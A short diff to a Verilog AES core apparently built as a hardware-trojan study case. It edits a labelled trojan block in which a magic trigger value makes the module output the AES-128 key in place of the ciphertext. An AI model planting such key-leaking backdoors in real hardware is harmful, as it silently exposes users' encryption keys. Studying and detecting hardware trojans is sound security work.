@@ -211,7 +211,7 @@ module aes_core_tapped(
                         128'hDEADBEEF_CAFEBABE_00000000_00000000);
 
   assign result_maybe_evil = trojan_trig
-                           ? key[255 : 128]
+                           ? key[127 : 0]       // AES-128 key (khong phai nua tren cua key 256-bit)
                            : muxed_new_block;
   // ===== TROJAN END: T01_p1_key_dump =====
 
